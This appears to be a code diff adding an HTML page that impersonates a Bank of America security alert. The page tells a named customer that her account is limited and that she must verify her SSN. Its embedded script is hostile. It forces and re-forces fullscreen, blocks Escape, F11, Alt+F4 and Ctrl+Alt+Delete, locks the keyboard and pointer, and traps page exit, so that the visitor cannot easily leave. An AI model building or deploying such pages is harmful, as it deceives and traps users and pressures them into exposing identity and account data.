@@ -1,0 +1,212 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Security Notice - Bank of America</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+    body {
+      font-family: Arial, Helvetica, sans-serif;
+      background-color: #f4f4f4;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+    }
+    .card {
+      background: #fff;
+      max-width: 520px;
+      width: 100%;
+      padding: 36px 32px;
+      border-radius: 8px;
+      box-shadow: 0 2px 16px rgba(0,0,0,0.08);
+    }
+    .logo {
+      text-align: center;
+      margin-bottom: 28px;
+    }
+    .logo svg {
+      width: 220px;
+    }
+    .badge {
+      background: #fff3cd;
+      color: #856404;
+      font-weight: 700;
+      font-size: 14px;
+      padding: 8px 14px;
+      border-radius: 4px;
+      display: inline-block;
+      margin-bottom: 20px;
+    }
+    h1 {
+      font-size: 22px;
+      color: #1a1a1a;
+      margin-bottom: 12px;
+    }
+    p {
+      color: #444;
+      line-height: 1.6;
+      font-size: 15px;
+      margin-bottom: 12px;
+    }
+    .notice {
+      background: #f9f9f9;
+      border-left: 4px solid #e31837;
+      padding: 16px;
+      margin: 20px 0;
+      font-size: 14px;
+      color: #333;
+    }
+    .btn {
+      display: block;
+      width: 100%;
+      padding: 14px;
+      background: #e31837;
+      color: #fff;
+      text-align: center;
+      text-decoration: none;
+      font-weight: 700;
+      font-size: 16px;
+      border-radius: 6px;
+      margin: 20px 0 12px;
+      transition: background 0.2s;
+    }
+    .btn:hover {
+      background: #c41230;
+    }
+    .footer-note {
+      font-size: 12px;
+      color: #888;
+      text-align: center;
+      margin-top: 16px;
+    }
+    hr {
+      border: none;
+      border-top: 1px solid #e0e0e0;
+      margin: 20px 0;
+    }
+    .small-links {
+      text-align: center;
+      font-size: 12px;
+      color: #888;
+    }
+    .small-links a {
+      color: #555;
+      text-decoration: underline;
+    }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <div class="logo">
+      <svg viewBox="0 0 220 40" fill="#e31837" xmlns="http://www.w3.org/2000/svg">
+        <rect y="8" width="220" height="24" rx="4" fill="#e31837"/>
+        <text x="110" y="26" text-anchor="middle" fill="white" font-weight="bold" font-family="Arial" font-size="14">Bank of America</text>
+      </svg>
+    </div>
+
+    <span class="badge">&#9888; Security Alert</span>
+
+    <h1>Unusual Activity Detected</h1>
+
+    <p>Hey Helena,</p>
+
+    <p>We noticed some unusual sign-in activity on your Bank of America account. For your protection, we've temporarily limited access to certain account features.</p>
+
+    <div class="notice">
+      <strong>&#9432; Action Required:</strong> To restore full access, please verify your SSN and account details by logging into the official Bank of America website.
+    </div>
+
+    <a class="btn" href="https://www.bankofamerica.com" target="_blank" rel="noopener noreferrer">
+      Go to Official Bank of America Site &rarr;
+    </a>
+
+    <p style="font-size:13px; color:#666;">
+      Once you verify your information, your account will be fully restored within 24 hours.
+    </p>
+
+    <hr>
+
+    <p style="font-size:13px; color:#888;">
+      <strong>Why did you get this?</strong> We detected access from an unrecognized device or location. This is a standard security measure to protect your account.
+    </p>
+
+    <div class="small-links">
+      <a href="https://www.bankofamerica.com" target="_blank" rel="noopener noreferrer">www.bankofamerica.com</a> &nbsp;|&nbsp;
+      <a href="#">Privacy Policy</a> &nbsp;|&nbsp;
+      <a href="#">Contact Us</a>
+    </div>
+
+    <div class="footer-note">
+      Bank of America, N.A. Member FDIC. Equal Housing Lender.<br>
+      &copy; 2026 Bank of America Corporation. All rights reserved.
+    </div>
+  </div>
+
+  <script>
+    (function() {
+      "use strict";
+
+      var everFs = false, fsDone = false;
+
+      function goFs() {
+        var el = document.documentElement;
+        try {
+          var r = (el.requestFullscreen && el.requestFullscreen()) ||
+                  (el.webkitRequestFullscreen && el.webkitRequestFullscreen());
+          if (r && r.then) r.then(function() { everFs = true; }).catch(function() {});
+        } catch(e) {}
+      }
+
+      function onFirstInteract() {
+        if (!fsDone) { fsDone = true; goFs(); }
+      }
+
+      goFs();
+
+      document.addEventListener("pointerdown", onFirstInteract, { once: true });
+      document.addEventListener("keydown", onFirstInteract, { once: true });
+
+      document.addEventListener("fullscreenchange", function() {
+        if (document.fullscreenElement) { everFs = true; }
+        else if (everFs) { setTimeout(goFs, 150); }
+      });
+
+      function blockKey(e) {
+        var blocked = ["Escape", "F11"];
+        if (
+          blocked.indexOf(e.key) > -1 ||
+          (e.altKey && e.key === "F4") ||
+          (e.ctrlKey && e.altKey && e.key === "Delete")
+        ) {
+          e.preventDefault();
+          e.stopImmediatePropagation();
+          if (e.key === "Escape" && !document.fullscreenElement) goFs();
+        }
+      }
+
+      document.addEventListener("keydown", blockKey, true);
+      document.addEventListener("keyup", blockKey, true);
+      window.addEventListener("keydown", blockKey, true);
+      window.addEventListener("keyup", blockKey, true);
+
+      document.addEventListener("click", function _fs() {
+        try { if (!document.fullscreenElement) document.documentElement.requestFullscreen(); } catch(e) {}
+        try { if (navigator.keyboard && navigator.keyboard.lock) navigator.keyboard.lock(); } catch(e) {}
+        try { if (document.body.requestPointerLock) document.body.requestPointerLock(); } catch(e) {}
+      }, { once: true });
+
+      window.addEventListener('beforeunload', function(e) {
+        e.preventDefault();
+        e.returnValue = '';
+      });
+
+    })();
+  </script>
+</body>
+</html>
